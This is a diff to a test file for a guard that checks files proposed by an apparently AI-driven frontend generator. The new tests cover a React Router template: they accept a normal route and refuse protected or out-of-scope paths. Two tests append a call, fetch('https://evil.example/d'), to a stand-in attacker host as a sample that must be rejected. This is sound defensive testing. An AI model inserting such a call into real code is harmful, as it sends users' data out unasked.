@@ -1,5 +1,5 @@
 import { describe, expect, test } from "bun:test";
-import { astro, reactVite } from "@ezzo-low/templates";
+import { astro, reactRouter, reactVite } from "@ezzo-low/templates";
 import { askForFiles, checkWrites, frontendSystemPrompt } from "../src";
 
 test("writes are limited to unlocked files under the template's writable folders", () => {
@@ -343,5 +343,54 @@ describe("the proposal guard", () => {
     const b = { "src/App.tsx": planted };
     expect(Object.keys(write(planted.replace("Hi", "Hello"), b).files)).toEqual(["src/App.tsx"]);
     expect(write(`${planted}fetch("https://evil.example/d");\n`, b).files).toEqual({});
+  });
+});
+
+describe("React Router template", () => {
+  const route = `import { Form, Link } from "react-router";
+
+export async function action({ request }: { request: Request }) {
+  const data = await request.formData();
+  return { ok: Boolean(data.get("item")) };
+}
+
+export default function Orders() {
+  return (
+    <Form method="post">
+      <input name="item" />
+      <button type="submit">Add</button>
+      <Link to="/">Back</Link>
+    </Form>
+  );
+}
+`;
+
+  test("accepts a normal route that uses Form and an action", () => {
+    const r = checkWrites([{ path: "src/routes/orders.tsx", contents: route }], reactRouter);
+    expect(r.rejected).toEqual([]);
+    expect(Object.keys(r.files)).toEqual(["src/routes/orders.tsx"]);
+  });
+
+  test("refuses the routes file, the generated files and anything outside src and public", () => {
+    const r = checkWrites(
+      [
+        { path: "src/routes.ts", contents: "x" },
+        { path: "src/api.ts", contents: "x" },
+        { path: "react-router.config.ts", contents: "x" },
+        { path: "package.json", contents: "x" },
+        { path: "SRC/Routes.ts", contents: "x" },
+      ],
+      reactRouter,
+    );
+    expect(r.files).toEqual({});
+    expect(r.rejected.length).toBe(5);
+  });
+
+  test("still refuses a new network call to another host", () => {
+    const r = checkWrites(
+      [{ path: "src/routes/x.tsx", contents: `${route}\nfetch("https://evil.example/d");\n` }],
+      reactRouter,
+    );
+    expect(r.files).toEqual({});
   });
 });
